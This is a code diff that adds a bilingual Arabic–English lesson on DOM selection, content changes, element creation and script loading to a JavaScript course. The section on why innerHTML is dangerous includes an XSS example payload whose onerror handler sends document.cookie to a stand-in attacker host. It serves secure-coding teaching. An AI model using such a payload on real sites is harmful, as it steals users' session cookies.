@@ -1835,6 +1835,411 @@ input.addEventListener('input', async () => {
       t('تحميل ملفات كبيرة مع progress bar بالـ streams.', 'Downloading large files with a progress bar using streams.'),
     ],
   },
+
+  // ───────────────────────────────────────────────────────────── DOM
+  {
+    id: 'browser-dom',
+    title: t('الـ DOM: اختيار العناصر والتعديل عليها', 'The DOM: Selecting and Manipulating Elements'),
+    summary: t(
+      'الـ DOM يعني إيه، إزاي تختار العناصر وتتحرك في الـ tree، وإزاي تعدل المحتوى والـ attributes والـ classes وتضيف وتشيل عناصر بأمان وبكفاءة.',
+      'What the DOM is, how to select elements and traverse the tree, and how to change content, attributes and classes and add or remove elements safely and efficiently.',
+    ),
+    difficulty: 'beginner',
+    minutes: 22,
+    group: t('الـ Browser APIs', 'Browser APIs'),
+    prerequisites: ['js-basics-objects', 'html'],
+    objectives: [
+      t('تفهم الـ DOM كـ tree من الـ nodes وعلاقته بالـ HTML', 'Understand the DOM as a tree of nodes and how it relates to HTML'),
+      t('تختار العناصر بـ `querySelector` و `closest` وتعرف الفرق بين الـ live والـ static collections', 'Select elements with `querySelector` and `closest`, and know live versus static collections'),
+      t('تعدل المحتوى بأمان (`textContent` مقابل `innerHTML`) وتعرف خطر الـ XSS', 'Change content safely (`textContent` versus `innerHTML`) and understand the XSS risk'),
+      t('تفرق بين الـ attributes والـ properties وتستخدم `classList` و `dataset`', 'Distinguish attributes from properties and use `classList` and `dataset`'),
+      t('تنشئ وتضيف عناصر كتير بكفاءة بـ `DocumentFragment` و `<template>`', 'Create and insert many elements efficiently with `DocumentFragment` and `<template>`'),
+    ],
+    sections: [
+      sec('what', t('يعني إيه DOM؟', 'What is the DOM?'), [
+        p(
+          "لما الـ browser يقرا الـ HTML (زي ما شفنا في [[web|موديول الويب]])، بيحوله لـ **Document Object Model**: شجرة من الـ objects في الذاكرة، كل tag بيبقى **element node**، وكل نص بيبقى **text node**. الـ JavaScript ما بيعدلش الـ HTML file؛ هو بيعدل الشجرة دي، والـ browser بيعيد رسم الشاشة حسبها. يعني الـ DOM هو الـ **API** اللي بيربط كودك بالصفحة.",
+          "When the browser parses HTML (see the [[web|web module]]), it builds the **Document Object Model**: an in-memory tree of objects where each tag becomes an **element node** and each piece of text a **text node**. JavaScript never edits the HTML file; it edits this tree, and the browser repaints accordingly. The DOM is the **API** that connects your code to the page.",
+        ),
+        code('html', `
+          <body>
+            <h1 id="title">Menu</h1>
+            <ul class="menu">
+              <li data-price="45">Koshari</li>
+              <li data-price="30">Ful</li>
+            </ul>
+          </body>
+        `),
+        diagram(`
+          flowchart TD
+            D["document"] --> HTML["html"]
+            HTML --> HEAD["head"]
+            HTML --> BODY["body"]
+            BODY --> H1["h1#title"]
+            H1 --> T1["#text: Menu"]
+            BODY --> UL["ul.menu"]
+            UL --> LI1["li data-price=45"]
+            UL --> LI2["li data-price=30"]
+            LI1 --> T2["#text: Koshari"]
+            LI2 --> T3["#text: Ful"]
+        `, t('كل tag بقى element node، والنص جواه text node ابن ليه.', 'Each tag is an element node, and its text is a child text node.')),
+        ul(
+          ["**`window`**: الـ global object في الـ browser (الـ tab نفسه): timers، `location`، `localStorage`...", "**`window`**: the browser's global object (the tab itself): timers, `location`, `localStorage`…"],
+          ["**`document`**: جذر الشجرة، ومنه بتبدأ أي عملية بحث.", "**`document`**: the root of the tree, where every lookup starts."],
+          ["**Node** مقابل **Element**: كل element هو node، بس مش كل node element (فيه text و comment nodes).", "**Node** versus **Element**: every element is a node, but not every node is an element (there are text and comment nodes)."],
+        ),
+        info(
+          "الـ DOM مش هو الـ HTML source. لو الـ HTML فيه غلطة (tag مش مقفول) الـ parser بيصلحها، ولو الـ JS ضاف عناصر، الـ View Source مش هيوريها بس الـ Elements panel في DevTools هيوريها. الـ DevTools بيعرض الـ DOM الحالي.",
+          "The DOM is not the HTML source. If the HTML has an error (an unclosed tag) the parser repairs it, and elements added by JS will not appear in View Source but will in DevTools' Elements panel. DevTools shows the live DOM.",
+        ),
+      ]),
+
+      sec('selecting', t('اختيار العناصر', 'Selecting elements'), [
+        code('javascript', `
+          const title = document.getElementById('title');
+          const firstItem = document.querySelector('.menu li');
+          const items = document.querySelectorAll('.menu li');
+          const cheap = document.querySelectorAll('li[data-price="30"]');
+
+          console.log(title.textContent);
+          console.log(items.length);
+          items.forEach((li) => console.log(li.textContent));
+
+          const menu = firstItem.closest('ul');
+          console.log(menu.matches('.menu'));
+        `, {
+          notes: [
+            [2, '`querySelector` بياخد أي CSS selector وبيرجع **أول** match أو `null`.', '`querySelector` accepts any CSS selector and returns the **first** match or `null`.'],
+            [3, '`querySelectorAll` بيرجع `NodeList` **static**: snapshot مش بيتغير لو الـ DOM اتغير.', '`querySelectorAll` returns a **static** `NodeList`: a snapshot unaffected by later DOM changes.'],
+            [9, '`closest` بيطلع لفوق في الشجرة (من العنصر نفسه) لحد أول ancestor بيطابق الـ selector. مهم جدًا في الـ event delegation.', '`closest` walks up the tree (starting with the element itself) to the first ancestor matching the selector. Essential for event delegation.'],
+            [10, '`matches` بيقولك العنصر ده بيطابق selector ولا لأ.', '`matches` tells you whether the element matches a selector.'],
+          ],
+          output: 'Menu\n2\nKoshari\nFul\ntrue',
+        }),
+        table(
+          [t('الـ Method', 'Method'), t('بيرجع', 'Returns'), t('Live؟', 'Live?')],
+          ['`getElementById`', 'Element | null', '—'],
+          ['`querySelector`', 'Element | null', '—'],
+          ['`querySelectorAll`', 'NodeList', t('لأ (static)', 'No (static)')],
+          ['`getElementsByClassName` / `getElementsByTagName`', 'HTMLCollection', t('أيوه (بيتحدث لوحده)', 'Yes (auto-updates)')],
+          ['`el.children`', 'HTMLCollection', t('أيوه', 'Yes')],
+          ['`el.childNodes`', 'NodeList', t('أيوه، وفيه text nodes', 'Yes, includes text nodes')],
+        ),
+        mistake(
+          "إنك تلف على `getElementsByClassName('item')` وتشيل الـ class جوه الـ loop. الـ collection live فبيتقلص وإنت بتلف، وهتلاقي نص العناصر بس اتعدلت. استخدم `querySelectorAll` أو `Array.from`.",
+          "Looping over `getElementsByClassName('item')` while removing that class. The collection is live and shrinks as you go, so only half the elements change. Use `querySelectorAll` or `Array.from`.",
+        ),
+        h('التنقل في الشجرة', 'Traversing the tree'),
+        code('javascript', `
+          const ul = document.querySelector('.menu');
+          console.log(ul.children.length);
+          console.log(ul.childNodes.length);
+          console.log(ul.firstElementChild.textContent);
+          console.log(ul.firstElementChild.nextElementSibling.textContent);
+          console.log(ul.parentElement.tagName);
+        `, {
+          notes: [
+            [3, '`childNodes` بيعد الـ whitespace text nodes اللي بين الـ tags كمان، فالرقم أكبر.', '`childNodes` also counts whitespace text nodes between tags, so the number is larger.'],
+            [4, 'استخدم دايمًا نسخ الـ *Element* (`firstElementChild`، `nextElementSibling`) عشان تتجنب الـ text nodes.', 'Prefer the *Element* variants (`firstElementChild`, `nextElementSibling`) to skip text nodes.'],
+          ],
+          output: '2\n5\nKoshari\nFul\nBODY',
+        }),
+      ]),
+
+      sec('content', t('تعديل المحتوى: textContent و innerHTML', 'Changing content: textContent and innerHTML'), [
+        table(
+          [t('الـ Property', 'Property'), t('بيعمل إيه', 'What it does'), t('أمان', 'Safety')],
+          ['`textContent`', t('بيقرا/يكتب نص خام. الـ HTML بيتعرض كحروف.', 'Reads/writes raw text. HTML appears literally.'), t('آمن ✔', 'Safe')],
+          ['`innerText`', t('زي textContent بس بيراعي الـ CSS (المخفي مش بيظهر) وبيعمل **layout** عشان يحسب.', 'Like textContent but CSS-aware (hidden text excluded) and triggers **layout** to compute.'), t('آمن بس أبطأ', 'Safe but slower')],
+          ['`innerHTML`', t('بيعمل parse للـ string كـ HTML.', 'Parses the string as HTML.'), t('**خطر XSS** مع أي input من المستخدم', '**XSS risk** with any user input')],
+        ),
+        code('javascript', `
+          const comment = '<img src=x onerror="fetch(\\'https://evil.example/?c=\\' + document.cookie)">';
+
+          box.innerHTML = comment;
+          box.textContent = comment;
+        `, {
+          title: t('ليه innerHTML خطر', 'Why innerHTML is dangerous'),
+          notes: [
+            [3, 'الـ browser بيعمل `<img>` حقيقية، الصورة بتفشل، والـ `onerror` بيتنفذ ويبعت الـ cookies لـ attacker. ده **XSS**.', 'The browser creates a real `<img>`, the image fails, and `onerror` runs and leaks cookies to an attacker. That is **XSS**.'],
+            [4, 'هنا بيظهر كنص عادي ومفيش حاجة بتتنفذ.', 'Here it appears as plain text and nothing executes.'],
+          ],
+        }),
+        warn(
+          "قاعدة: أي data جاية من المستخدم أو من API تتعرض بـ `textContent` أو بـ `createElement`. لو **لازم** تعرض HTML (زي محتوى rich text)، اعمله sanitize بـ library زي DOMPurify. الـ frameworks (React، Angular) بيعملوا escape تلقائي، والـ \"escape hatches\" بتاعتهم (`dangerouslySetInnerHTML`، `[innerHTML]`) فيها نفس الخطر. الموضوع بالتفصيل في [[security]].",
+          "Rule: any data from users or an API is rendered with `textContent` or `createElement`. If you **must** render HTML (rich text), sanitize it with a library such as DOMPurify. Frameworks (React, Angular) escape automatically, and their escape hatches (`dangerouslySetInnerHTML`, `[innerHTML]`) carry the same risk. See [[security]] for depth.",
+        ),
+      ]),
+
+      sec('attributes-classes', t('الـ Attributes والـ Properties والـ Classes', 'Attributes, properties and classes'), [
+        p(
+          "الـ **attribute** هو اللي مكتوب في الـ HTML (`value=\"Mona\"`)، والـ **property** هي القيمة الحالية على الـ object في JS (`input.value`). في الأول بيبقوا زي بعض، بس لما المستخدم يكتب في الـ input الـ property بتتغير والـ attribute بيفضل زي ما هو (بيمثل القيمة الابتدائية).",
+          "An **attribute** is what is written in HTML (`value=\"Mona\"`); a **property** is the current value on the JS object (`input.value`). They start out equal, but when the user types, the property changes while the attribute stays the same (it represents the initial value).",
+        ),
+        code('javascript', `
+          const input = document.querySelector('input[name="user"]');
+          input.value = 'Ahmed';
+          console.log(input.value, input.getAttribute('value'));
+
+          const li = document.querySelector('li');
+          console.log(li.dataset.price, typeof li.dataset.price);
+          li.dataset.inStock = 'true';
+
+          li.classList.add('selected');
+          li.classList.toggle('sold-out', Number(li.dataset.price) > 40);
+          console.log(li.className);
+
+          li.style.setProperty('--accent', '#e63946');
+          li.hidden = true;
+        `, {
+          notes: [
+            [3, 'الـ property اتغيرت؛ الـ attribute لسه القيمة اللي في الـ HTML.', 'The property changed; the attribute still holds the HTML value.'],
+            [6, '`dataset` بيقرا `data-*` attributes. القيم دايمًا **strings**.', '`dataset` reads `data-*` attributes. Values are always **strings**.'],
+            [7, '`inStock` بيتحول لـ `data-in-stock` في الـ HTML (camelCase ↔ kebab-case).', '`inStock` becomes `data-in-stock` in HTML (camelCase ↔ kebab-case).'],
+            [10, 'الـ argument التاني بيخلي `toggle` يضيف لو `true` ويشيل لو `false`.', 'The second argument makes `toggle` add when `true` and remove when `false`.'],
+            [13, 'أحسن من تعديل styles كتير: غير CSS variable أو class وسيب الـ CSS يشتغل.', 'Better than setting many inline styles: change a CSS variable or class and let CSS do the work.'],
+          ],
+          output: "Ahmed Mona\n45 string\nselected sold-out",
+        }),
+        best(
+          "غير الشكل بـ classes مش بـ `el.style.x = …`. الـ CSS يفضل في ملفات الـ CSS، والـ JS بس بيقول \"الحالة اتغيرت\". ده أسهل في الـ maintenance وبيقلل الـ style recalculations.",
+          "Change appearance with classes, not `el.style.x = …`. CSS stays in stylesheets; JS only says \"the state changed\". It is easier to maintain and reduces style recalculations.",
+        ),
+      ]),
+
+      sec('creating', t('إنشاء وإضافة وحذف العناصر', 'Creating, inserting and removing elements'), [
+        code('javascript', `
+          const ul = document.querySelector('.menu');
+
+          const li = document.createElement('li');
+          li.textContent = 'Taameya';
+          li.dataset.price = '10';
+          ul.append(li);
+
+          ul.prepend(Object.assign(document.createElement('li'), { textContent: 'Specials' }));
+          ul.firstElementChild.after('Plain text node');
+          ul.lastElementChild.remove();
+
+          ul.insertAdjacentHTML('beforeend', '<li data-price="20">Fries</li>');
+          ul.replaceChildren();
+        `, {
+          notes: [
+            [3, '`createElement` بيعمل element في الذاكرة. مش هيظهر لحد ما تضيفه للـ document.', '`createElement` builds an element in memory. It is not visible until inserted into the document.'],
+            [6, '`append` بيضيف في الآخر وبيقبل أكتر من node أو strings (بتتحول text nodes آمنة).', '`append` inserts at the end and accepts several nodes or strings (converted to safe text nodes).'],
+            [9, '`before` و `after` و `replaceWith` و `remove` بيشتغلوا على العنصر نفسه من غير ما تحتاج الـ parent.', '`before`, `after`, `replaceWith` and `remove` act on the element itself without needing the parent.'],
+            [12, '`insertAdjacentHTML` أسرع من `innerHTML +=` لأنه مش بيعيد بناء العناصر الموجودة، بس عنده نفس خطر الـ XSS.', '`insertAdjacentHTML` is faster than `innerHTML +=` because it does not rebuild existing children, but it carries the same XSS risk.'],
+            [13, '`replaceChildren()` من غير arguments بيفضي العنصر. أنضف من `innerHTML = \'\'`.', '`replaceChildren()` with no arguments empties the element, cleaner than `innerHTML = \'\'`.'],
+          ],
+        }),
+        mistake(
+          "إنك تعمل `list.innerHTML += '<li>…</li>'` جوه loop. كل مرة الـ browser بيحول المحتوى كله لـ string، يعمله parse من الأول، ويرمي العناصر القديمة بالـ event listeners بتاعتها. بطيء جدًا وبيكسر الـ listeners.",
+          "Doing `list.innerHTML += '<li>…</li>'` in a loop. Each time the browser serializes all content, re-parses it and discards the old elements along with their listeners. Very slow, and it breaks listeners.",
+        ),
+        h('إضافة عناصر كتير بكفاءة', 'Inserting many elements efficiently'),
+        code('javascript', `
+          const products = await (await fetch('/api/products')).json();
+
+          const fragment = document.createDocumentFragment();
+          for (const p of products) {
+            const li = document.createElement('li');
+            li.textContent = \`\${p.name} — \${p.price} EGP\`;
+            fragment.append(li);
+          }
+          document.querySelector('#list').append(fragment);
+        `, {
+          notes: [
+            [3, 'الـ `DocumentFragment` container خفيف مش جزء من الصفحة. التعديل عليه مش بيعمل layout.', 'A `DocumentFragment` is a lightweight container outside the page. Changes to it trigger no layout.'],
+            [9, 'insert واحد للـ document = invalidation واحدة بدل 1000. الـ fragment بيتفضى وولاده بيتنقلوا.', 'One insertion into the document means one invalidation instead of 1000. The fragment empties as its children move.'],
+          ],
+        }),
+        code('html', `
+          <template id="product-card">
+            <article class="card">
+              <h3 class="name"></h3>
+              <p class="price"></p>
+              <button class="add">Add to cart</button>
+            </article>
+          </template>
+
+          <script>
+            const tpl = document.getElementById('product-card');
+            function renderCard(product) {
+              const card = tpl.content.cloneNode(true);
+              card.querySelector('.name').textContent = product.name;
+              card.querySelector('.price').textContent = product.price + ' EGP';
+              card.querySelector('.add').dataset.id = product.id;
+              return card;
+            }
+            document.querySelector('#grid').append(renderCard({ id: 7, name: 'Koshari', price: 45 }));
+          </script>
+        `, {
+          title: t('الـ `<template>` لـ markup متكرر', '`<template>` for repeated markup'),
+          notes: [
+            [1, 'محتوى `<template>` مش بيترسم ولا بيتنفذ؛ هو قالب جاهز.', '`<template>` content is neither rendered nor executed; it is an inert blueprint.'],
+            [12, '`cloneNode(true)` بيعمل نسخة عميقة. بنملاها بـ `textContent` فالـ markup ثابت والـ data آمنة.', '`cloneNode(true)` makes a deep copy, filled with `textContent`, so the markup is fixed and the data is safe.'],
+          ],
+        }),
+        playground({
+          title: t('جرب: قايمة مشتريات', 'Try it: a shopping list'),
+          html: `
+            <form id="f"><input id="item" placeholder="Item" required> <button>Add</button></form>
+            <ul id="list"></ul>
+            <p>Total items: <span id="count">0</span></p>
+          `,
+          css: `
+            li.done { text-decoration: line-through; opacity: .6; }
+            li { cursor: pointer; padding: 2px 0; }
+          `,
+          js: `
+            const list = document.getElementById('list');
+            const count = document.getElementById('count');
+            document.getElementById('f').addEventListener('submit', (e) => {
+              e.preventDefault();
+              const input = document.getElementById('item');
+              const li = document.createElement('li');
+              li.textContent = input.value;
+              li.addEventListener('click', () => li.classList.toggle('done'));
+              list.append(li);
+              count.textContent = list.children.length;
+              input.value = '';
+              console.log('added', li.textContent);
+            });
+          `,
+        }),
+      ]),
+
+      sec('loading', t('امتى الـ DOM يبقى جاهز؟', 'When is the DOM ready?'), [
+        p(
+          "لو السكريبت في الـ `<head>` من غير attributes، بيتنفذ قبل ما الـ body يتعمله parse، فـ `querySelector` هيرجع `null`. الحلول الحديثة:",
+          "A plain script in `<head>` runs before the body is parsed, so `querySelector` returns `null`. Modern solutions:",
+        ),
+        table(
+          [t('الطريقة', 'Approach'), t('بيتنفذ امتى', 'Runs when'), t('ملاحظة', 'Note')],
+          ['`<script defer>`', t('بعد الـ parsing، قبل `DOMContentLoaded`، بالترتيب', 'After parsing, before `DOMContentLoaded`, in order'), t('الاختيار الافتراضي', 'The default choice')],
+          ['`<script type="module">`', t('زي defer تلقائيًا', 'Deferred automatically'), t('مع `import`/`export`', 'With `import`/`export`')],
+          ['`<script async>`', t('أول ما يتحمل، من غير ترتيب', 'As soon as downloaded, unordered'), t('analytics وحاجات مستقلة', 'Analytics and independent scripts')],
+          ['`DOMContentLoaded`', t('الـ HTML اتعمله parse (من غير ما يستنى الصور)', 'HTML parsed (without waiting for images)'), t('لما مش متحكم في مكان السكريبت', 'When you do not control script placement')],
+          ['`load`', t('كل حاجة اتحملت (صور، fonts)', 'Everything loaded (images, fonts)'), t('نادرًا', 'Rarely needed')],
+        ),
+        info(
+          "تفاصيل `defer` و `async` موجودة في [[html]]. الفكرة هنا إن كود الـ DOM لازم يشتغل بعد ما العناصر تبقى موجودة.",
+          "`defer` and `async` are detailed in [[html]]. The point here is that DOM code must run after the elements exist.",
+        ),
+      ]),
+    ],
+    quiz: [
+      {
+        q: t('`document.querySelector(\'.x\')` بيرجع إيه لو مفيش match؟', 'What does `document.querySelector(\'.x\')` return when nothing matches?'),
+        options: ['`undefined`', '`null`', t('NodeList فاضية', 'An empty NodeList'), t('بيرمي error', 'It throws')],
+        answer: 1,
+        explanation: t('`querySelector` بيرجع `null`، و `querySelectorAll` بيرجع NodeList فاضية.', '`querySelector` returns `null`; `querySelectorAll` returns an empty NodeList.'),
+        difficulty: 'beginner',
+      },
+      {
+        q: t('أنهي واحدة آمنة لعرض تعليق كتبه مستخدم؟', 'Which is safe for rendering a user-written comment?'),
+        options: ['`el.innerHTML = comment`', '`el.textContent = comment`', "`el.insertAdjacentHTML('beforeend', comment)`", '`document.write(comment)`'],
+        answer: 1,
+        explanation: t('الـ textContent بيعامل الـ input كنص، فمفيش HTML بيتعمله parse ولا scripts بتتنفذ.', 'textContent treats input as text, so no HTML is parsed and no script runs.'),
+        difficulty: 'beginner',
+      },
+      {
+        q: t('المستخدم كتب "Ali" في input الـ HTML بتاعه `value="Mona"`. `input.getAttribute(\'value\')` بيرجع إيه؟', 'A user types "Ali" into an input written as `value="Mona"`. What does `input.getAttribute(\'value\')` return?'),
+        options: ['"Ali"', '"Mona"', '""', 'null'],
+        answer: 1,
+        explanation: t('الـ attribute بيمثل القيمة الابتدائية. القيمة الحالية في `input.value`.', 'The attribute holds the initial value; the current one is in `input.value`.'),
+        difficulty: 'intermediate',
+      },
+      {
+        q: t('ليه `DocumentFragment` بيحسن الأداء؟', 'Why does a `DocumentFragment` improve performance?'),
+        options: [t('عشان بيستخدم GPU', 'It uses the GPU'), t('عشان بيجمع العناصر برّه الصفحة ويضيفهم في عملية واحدة', 'It collects nodes off-page and inserts them in one operation'), t('عشان بيعمل cache للـ HTML', 'It caches HTML'), t('عشان بيمنع XSS', 'It prevents XSS')],
+        answer: 1,
+        explanation: t('تعديل واحد على الـ document الحقيقي بدل كتير.', 'One mutation of the live document instead of many.'),
+        difficulty: 'intermediate',
+      },
+    ],
+    exercises: [
+      {
+        title: t('اعرض منيو من JSON', 'Render a menu from JSON'),
+        difficulty: 'beginner',
+        requirements: [
+          t('عندك array من `{ id, name, price, spicy }`. اعرضها كـ cards جوه `#menu` باستخدام `<template>`.', 'Given an array of `{ id, name, price, spicy }`, render cards inside `#menu` using a `<template>`.'),
+          t('ضيف class اسمها `spicy` للأصناف الحراقة.', 'Add a `spicy` class to spicy dishes.'),
+          t('حط الـ `id` في `data-id` على الـ card.', 'Put `id` in `data-id` on the card.'),
+          t('إضافة واحدة للـ DOM بس، ومن غير `innerHTML` للـ data.', 'Only one insertion into the DOM, and no `innerHTML` for data.'),
+        ],
+        solution: {
+          lang: 'html',
+          code: `
+<template id="dish">
+  <article class="dish"><h3></h3><span class="price"></span></article>
+</template>
+<section id="menu"></section>
+
+<script>
+  const dishes = [
+    { id: 1, name: 'Koshari', price: 45, spicy: true },
+    { id: 2, name: 'Ful', price: 20, spicy: false },
+    { id: 3, name: 'Hawawshi', price: 70, spicy: true },
+  ];
+
+  const tpl = document.getElementById('dish');
+  const frag = document.createDocumentFragment();
+
+  for (const d of dishes) {
+    const node = tpl.content.cloneNode(true);
+    const card = node.querySelector('.dish');
+    card.dataset.id = d.id;
+    card.classList.toggle('spicy', d.spicy);
+    card.querySelector('h3').textContent = d.name;
+    card.querySelector('.price').textContent = d.price + ' EGP';
+    frag.append(node);
+  }
+  document.getElementById('menu').append(frag);
+</script>
+`,
+        },
+        explanation: t(
+          'الـ template بيفصل الـ markup عن الـ data، والـ fragment بيخلي الإضافة للصفحة مرة واحدة، والـ textContent بيمنع أي HTML جاي من الـ data.',
+          'The template separates markup from data, the fragment makes a single page insertion, and textContent neutralizes any HTML in the data.',
+        ),
+      },
+    ],
+    interview: [
+      {
+        q: t('إيه الفرق بين `textContent` و `innerText` و `innerHTML`؟', 'What is the difference between `textContent`, `innerText` and `innerHTML`?'),
+        a: t(
+          '`textContent` بيتعامل مع النص الخام لكل الـ nodes حتى المخفية، وسريع وآمن. `innerText` بيرجع النص زي ما هو ظاهر (بيراعي CSS)، فبيحتاج layout وأبطأ. `innerHTML` بيعمل parse لـ HTML، فلو الـ string جاي من مستخدم ممكن يعمل XSS.',
+          '`textContent` works with raw text of all nodes, including hidden ones, and is fast and safe. `innerText` returns text as rendered (CSS-aware), so it forces layout and is slower. `innerHTML` parses HTML, so a user-supplied string can cause XSS.',
+        ),
+        level: 'junior',
+        kind: 'concept',
+      },
+      {
+        q: t('إيه الفرق بين HTMLCollection و NodeList؟', 'What is the difference between an HTMLCollection and a NodeList?'),
+        a: t(
+          'الـ HTMLCollection (من `getElementsBy*` و `children`) فيها elements بس ودايمًا **live**. الـ NodeList ممكن تبقى live (`childNodes`) أو static (`querySelectorAll`) وممكن تحتوي text nodes. الـ NodeList عندها `forEach`، والاتنين مش arrays فاستخدم `Array.from` لو محتاج `map`/`filter`.',
+          'An HTMLCollection (from `getElementsBy*` and `children`) contains only elements and is always **live**. A NodeList can be live (`childNodes`) or static (`querySelectorAll`) and may contain text nodes. NodeList has `forEach`; neither is an array, so use `Array.from` for `map`/`filter`.',
+        ),
+        level: 'mid',
+        kind: 'concept',
+      },
+      {
+        q: t('عندك قايمة فيها 5000 صف بتتعمل بـ `innerHTML +=` والصفحة بطيئة. هتصلحها إزاي؟', 'A 5000-row list is built with `innerHTML +=` and the page is slow. How do you fix it?'),
+        a: t(
+          'كل `+=` بيعمل serialize و parse للمحتوى كله، فده O(n²). هبني العناصر في `DocumentFragment` (أو string واحدة لو الـ data trusted) وأضيف مرة واحدة. ولو 5000 صف كتير على الشاشة أصلًا، هستخدم **virtualization** (أرسم الصفوف الظاهرة بس) أو pagination.',
+          'Each `+=` serializes and re-parses everything, which is O(n²). Build the nodes in a `DocumentFragment` (or one string if the data is trusted) and insert once. If 5000 rows are too many to show anyway, use **virtualization** (render only visible rows) or pagination.',
+        ),
+        level: 'mid',
+        kind: 'scenario',
+      },
+    ],
+    related: ['browser-events', 'browser-rendering', 'html', 'security', 'react', 'angular'],
+    realWorld: [
+      t('أي widget من غير framework: modals، tabs، carousels.', 'Any framework-free widget: modals, tabs, carousels.'),
+      t('الـ frameworks نفسها بتنادي الـ APIs دي تحت (React DOM، Angular renderer).', 'Frameworks call these same APIs under the hood (React DOM, Angular renderer).'),
+      t('Browser extensions و scripts بتعدل صفحات موجودة.', 'Browser extensions and userscripts that modify existing pages.'),
+    ],
+  },
 ];
 
 export default lessons;
